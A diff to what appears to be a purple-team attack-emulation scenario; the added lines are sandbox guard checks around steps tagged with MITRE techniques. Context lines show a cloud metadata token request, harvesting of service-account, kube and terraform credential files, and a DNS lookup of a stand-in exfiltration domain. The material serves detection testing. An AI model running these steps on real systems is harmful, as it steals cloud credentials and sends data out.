@@ -48,6 +48,7 @@ alerts into ONE incident keyed on src_host within the correlation window.
 `id: step-01` · identity `runner` · [`T1195.002`](https://attack.mitre.org/techniques/T1195/002/) · platforms `linux` `container`
 
 ```bash
+rm -rf /tmp/cortexsim-mp-028 && mkdir -m 700 /tmp/cortexsim-mp-028 || { echo "sandbox /tmp/cortexsim-mp-028 could not be created fresh: something else is at that path" >&2; exit 1; }
 W=/tmp/cortexsim-mp-028/pkg
 mkdir -p "$W" /tmp/cortexsim-mp-028/run
 cat > "$W/package.json" <<'JSON'
@@ -79,6 +80,7 @@ cat /tmp/cortexsim-mp-028/run/math_init.ran
 `id: step-02` · identity `runner` · [`T1003.007`](https://attack.mitre.org/techniques/T1003/007/) · platforms `linux` `container` · descends from `step-01` via `process_lineage`
 
 ```bash
+[ "$(stat -c %F:%u:%a /tmp/cortexsim-mp-028 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox /tmp/cortexsim-mp-028 is missing or not ours: step-01 did not complete" >&2; exit 1; }
 D=/tmp/cortexsim-mp-028
 cp /bin/sleep "$D/Runner.Worker"
 python3 - "$D/Runner.Worker" <<'PY'
@@ -114,6 +116,7 @@ PY
 `id: step-03` · identity `runner` · [`T1552.005`](https://attack.mitre.org/techniques/T1552/005/) · platforms `linux` `container` · descends from `step-01` via `process_lineage`
 
 ```bash
+[ "$(stat -c %F:%u:%a /tmp/cortexsim-mp-028 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox /tmp/cortexsim-mp-028 is missing or not ours: step-01 did not complete" >&2; exit 1; }
 D=/tmp/cortexsim-mp-028
 H="${IMDS_HOST:-${STAGE_HOST:-127.0.0.1}}"
 TOK=$(curl -s --max-time 2 -X PUT "http://$H/latest/api/token" -H 'X-aws-ec2-metadata-token-ttl-seconds: 21600')
@@ -139,6 +142,7 @@ ls -l "$SA/token" "$KC/config" "$D/harvest/infra/terraform.tfstate"
 `id: step-04` · identity `runner` · [`T1546`](https://attack.mitre.org/techniques/T1546/) · platforms `linux` `container` · descends from `step-01` via `process_lineage`
 
 ```bash
+[ "$(stat -c %F:%u:%a /tmp/cortexsim-mp-028 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox /tmp/cortexsim-mp-028 is missing or not ours: step-01 did not complete" >&2; exit 1; }
 WS=/tmp/cortexsim-mp-028/workspace
 mkdir -p "$WS/.vscode" "$WS/.claude"
 cp /tmp/cortexsim-mp-028/pkg/setup.mjs "$WS/.vscode/setup.mjs"
@@ -161,6 +165,7 @@ ls -la "$WS/.vscode" "$WS/.claude"
 `id: step-05` · identity `runner` · [`T1041`](https://attack.mitre.org/techniques/T1041/) · platforms `linux` `container` · descends from `step-01` via `process_lineage`
 
 ```bash
+[ "$(stat -c %F:%u:%a /tmp/cortexsim-mp-028 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox /tmp/cortexsim-mp-028 is missing or not ours: step-01 did not complete" >&2; exit 1; }
 D=/tmp/cortexsim-mp-028
 dig +short awqhnjewqjkl.icu @${LAB_RESOLVER:-127.0.0.53}
 python3 -c 'import json,os,sys; d=sys.argv[1]; print(json.dumps({f: os.path.getsize(os.path.join(r, f)) for r, _, fs in os.walk(d) for f in fs}))' "$D/harvest" | gzip > "$D/bundle.json.gz"
